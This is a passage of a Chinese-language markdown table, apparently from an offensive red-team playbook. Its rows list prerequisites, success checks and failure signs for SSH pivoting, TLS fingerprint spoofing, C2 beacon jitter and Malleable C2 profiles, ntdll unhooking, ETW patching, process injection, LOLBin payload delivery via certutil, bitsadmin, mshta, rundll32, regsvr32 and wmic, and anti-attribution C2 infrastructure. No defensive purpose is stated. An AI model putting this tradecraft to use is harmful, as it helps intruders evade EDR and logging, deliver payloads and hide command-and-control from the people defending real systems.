+| 4.3 ssh -L / -R / -D | 跳板 `AllowTcpForwarding yes`；`GatewayPorts clientspecified`（`-L 0.0.0.0`）；22/tcp 可达；密钥登录 | `ss -lntp` 出现 `ssh` 监听 `:1080`；`curl --socks5-hostname 127.0.0.1:1080 http://10.10.10.20/` 回内容；`-R` 侧 VPS `ss -lntp` 出现 `:2222` 且 `ssh -p 2222` 拿到 banner | `channel 2: open failed: administratively prohibited`（转发被禁）；`connection refused`；`port already in use`；`timeout` |
+| 4.4 多级跳板串联 | 每跳 22/tcp 或隧道端口；`socat` / `frps` 落地端；`proxychains4.conf` 两行 `socks5` | 每跳本地端口 `ss -lntp` 有监听（2222 / 3333 / 1080）；最终 `curl --socks5-hostname 127.0.0.1:1080 http://[D_INTERNAL]/` 回 200；`ping -M do -s 1400` 探出 MTU ≥1380 | 中段 `EOF` / `connection reset`（MTU 塌陷）；`timeout`；某跳端口未监听；`no route to host` |
+| 5.1 JA3 / JA4 伪装 | `uTLS` 或 `curl_cffi`；443 出网；`tls.peet.ws` 可达；Nginx 放开 Chrome 套件 | `curl -s https://tls.peet.ws/api/all` 的 `.tls.ja3_hash` = `cd08e31494f9531f560d64c695473da9`（与 Chrome 一致）；`.tls.ja4` 前缀 `t13d1516h2_`；`.http2.akamai` 与 chrome124 基线同值 | ja3 与 Chrome 基线不符（Go / Python 默认指纹）；`EOF`（TLSv1.3 套件被裁）；`403`（WAF 指纹拦截） |
+| 5.2 sleep + jitter | profile 或生成参数写死 `beacon_interval` 加 `beacon_jitter`；会话内 `sleep` 权限 | `tshark -r cap.pcap -Y 'http.request' -T fields -e frame.time_delta` 相邻间隔落在 37.8–82.2 s（60±37%）、均值 ≈60 s；包长非定值 | 间隔恒为 60.0 s（jitter 未生效）；间隔 <5 s 且 20–200 KB/s（sleep 未落地）；`timeout` 后会话掉线 |
+| 5.3 Malleable C2 字段 | `c2lint`；teamserver 起 443；profile 的 `http-get` / `http-post` 两节完整 | `./c2lint ./profiles/c2.profile` 退出码 0 无 `ERROR`；`curl -sI https://[TEAM_SERVER]/api/v2/config` 回 `Server: nginx`；`tcpdump` 抓到的 URI 只在 `/api/v2/config`、`/assets/js/main.js`、`/static/img/logo.png` 三条内 | `c2lint` 报语法错；`Server` 头与前置 CDN 不一致；URI 回 `404`（profile 未生效） |
+| 5.4 SysWhispers3 | `python3`；`x86_64-w64-mingw32-gcc`；`--resolve` 取 syscall 号；目标机 ntdll 版本一致 | `syscalls.c` / `syscalls.h` / `syscallsstubs.asm` 三件齐；`objdump -d` 里 `syscall` 指令数 ≥ 调用点数；运行时 `syscall` 返回地址落在 `ntdll.dll` 映像区间内 | `undefined reference to Nt*`；`STATUS_INVALID_SYSTEM_SERVICE`（号错配）；`syscall` 落在匿名 RWX 区 |
+| 5.5 Unhooking | `LoadLibraryExA(..., DONT_RESOLVE_DLL_REFERENCES)` 可用；`VirtualProtect` 能改 `.text`；磁盘 ntdll 可读 | 内存 `ntdll` 的 `.text` 与 `C:\Windows\System32\ntdll.dll` 同段 SHA256 相同；EDR 的 `E9 xx xx xx xx` 五字节消失、恢复 `4C 8B D1 B8` | `VirtualProtect` 回 `ERROR_ACCESS_DENIED`；比对哈希仍不一致（第二层 hook）；进程崩 `0xC0000005` |
+| 5.6 ETW patch | `GetProcAddress` 拿到 `EtwEventWrite`；`VirtualProtect` 单字节改 `PAGE_EXECUTE_READWRITE`；进程权限足够 | `EtwEventWrite` 首字节变 `0xC3`；`EtwEventWriteFull` / `NtTraceEvent` 同为 `0xC3`；`logman query providers` 后 `.NET Runtime` 事件不再新增 | 首字节仍为 `4C` / `48`（补丁未落地）；`VirtualProtect` 回 `ERROR_ACCESS_DENIED`；`.NET` 事件照旧上报 |
+| 5.7 五种进程注入 | 目标进程句柄（`PROCESS_VM_WRITE`、`PROCESS_VM_OPERATION`、`PROCESS_CREATE_THREAD`，同完整性级别）；注入器（Donut / sRDI）；磁盘映像可读（手法 4 / 5） | 目标进程存活且 `Get-Process -Id [PID]` 内出现非模块归属的 RWX 私有段；`Get-Process` 过滤 `Path`-存在-而-`Test-Path`-为假 的条目有输出（手法 5）；回连进程名 ≠ 注入目标 | `OpenProcess` 返回 `5`（拒绝访问）；`CreateRemoteThread` 失败；目标进程崩溃；回连无 session（`session not established`） |
+| 6.1 certutil -urlcache | `certutil.exe`（系统自带）；80/443 到落地服务器；`C:\ProgramData` 写权限；`INetCache` 可写 | 目标文件大小与源一致（`dir C:\ProgramData\a.exe` 字节数相同，`certutil -hashfile ... SHA256` 两端哈希相同）；服务端 access log 200 加 UA `Microsoft-CryptoAPI/10.0` | `0x80072ee2`（`timeout`）；`0x80070005`（写权限）；文件 0 字节、哈希不符 |
+| 6.2 bitsadmin /transfer | BITS 服务启动；`svchost.exe -k netsvcs` 可出网；目标目录写权限；job 名不冲突 | `bitsadmin /list /allusers /verbose` 状态 `TRANSFERRED`；`Get-BitsTransfer -AllUsers` 的 `JobState` = `Transferred`；目标文件哈希与源一致 | 状态卡 `CONNECTING` / `TRANSIENT_ERROR`；`0x80072EE7`（解析失败或 `timeout`）；`0x80070005` |
+| 6.3 mshta http:// | `mshta.exe`；80/443 到 `.hta` 托管；`WScript.Shell` 未被策略拦 | 服务端日志 `GET /a.hta` 回 200 且 UA 为 `MSIE 7.0`；目标侧进程树 `mshta.exe` → `powershell.exe` 子进程出现；C2 上线记录落地 | `mshta` 秒退无子进程；`404`；`zone` 提示拦脚本；`timeout` |
+| 6.4 rundll32 javascript: | `rundll32.exe` 加 `mshtml.dll`；`.sct` 静态托管；80/443 可达 | 服务端日志 `GET /payload.sct` 回 200；`rundll32.exe` 派生 `powershell.exe`；命令行命中 `javascript:` 加 `mshtml` 加 `RunHTMLApplication` 三连 | `rundll32` 无子进程且无外连；`404`；`ActiveXObject` 被拦（`0x800A01AD`） |
+| 6.5 regsvr32 /s /u /i: | `regsvr32.exe` 加 `scrobj.dll`；`.sct` 托管；`urlmon` 可出网；`/u /i:` 未被策略禁 | 服务端日志 `GET /payload.sct` 回 200 且本地无 `.sct` 落盘；`netstat -ano` 里 `[REG_PID]` 有 ESTABLISHED 外连、进程无子进程 | `0x80070005`（`scrobj` 注册被拦）；`404`；无外连（`urlmon` 代理受阻） |
+| 6.6 wmic process call create | `Winmgmt` 服务（135/tcp 加动态 RPC）；本地管理员；远程需 `[DOMAIN]\[USER]` 凭据加 135 可达 | 返回 `ReturnValue = 0;`；`wmic process get name,processid,parentprocessid` 里新进程 `ParentProcessId` 指向 `WmiPrvSE.exe`；WMI-Activity 事件 EID 5857 / 5860 / 5861 | `Invalid class` 或 `Access is denied`（`0x80070005`）；RPC `connection refused`；`timeout`（135 被过滤） |
+| 7.1 域名 / 证书 / 分类 | 域名加 DNS 可改；`certbot`（DNS-01）；`nginx -t` 通过；证书私钥可读 | `nginx -t` 打 `syntax is ok` 加 `test is successful`；`openssl s_client -servername cdn.example.com` 的 SAN 含该域名；`curl -sI https://cdn.example.com/` 回 200，`curl -A curl` 拿 302 到诱饵站 | `cannot load certificate`（`nginx -t`）；CT 日志出现计划外 SAN；`403` / `502`（回源证书不匹配） |
+| 7.2 VPS 选择 | 独立 IP（非共享 NAT）；443/80 入站开放；rDNS 可改；按小时计费可销毁 | `ss -tlnp` 出现 `:443`、`:80`、`:8080`、`:7000` 四条监听；`abuseConfidenceScore` = 0；`dig -x [IP] +short` 回设定 PTR；`ping -c3` 往返 <60 ms | 25/tcp 出站被封；`abuseConfidenceScore` >0；PTR 改不动；`connection refused`（面板防火墙未放行） |
+| 7.3 IP 轮换 | DNS 低 TTL（60）；多 A 记录或 Nginx stream `upstream`；`nginx -s reload` 权限 | `dig +short cdn.example.com` 回全部 A 记录；逐 IP `curl --resolve cdn.example.com:443:$ip -w '%{http_code}'` 全为 200 / 302；旧 IP `curl -sI --resolve cdn.example.com:443:[OLD_IP]` 回 302 | 某 IP `timeout` / `connection refused`；TTL 未生效、旧记录仍缓存；`502`（upstream 全挂） |
+| 7.4 反溯源 | `ufw` / `iptables`；`sshd_config` 可改；teamserver 只开必要端口；基础设施账号与个人账号零交集 | `ufw status verbose` 显 `Default: deny (incoming)` 且只有白名单行；`ss -lntp` 只有 443 与 50050；`ssh -o PreferredAuthentications=password` 被拒 | `ss -lntp` 露出 22 / 3389 / 50050 到全网段；`ufw` 规则为空；口令登录仍可用 |
+| 7.5 出网条件 → 选型 | 四类探测：`nc -zv [H] 443`、`dig @8.8.8.8 [D]`、`nc -zvu [H] 53`、`curl -I https://api.telegram.org`；决策树五步 | 四类探测唯一命中一类，对应通道 5 min 内起链路（`ip a` 见 `dns0` / `sessions` 非空 / `ss -lntp` 见 443 长连） | 四类全不通（无出网，转内网跳板）；探测全 `timeout`；通道起后无会话（`session not established`） |
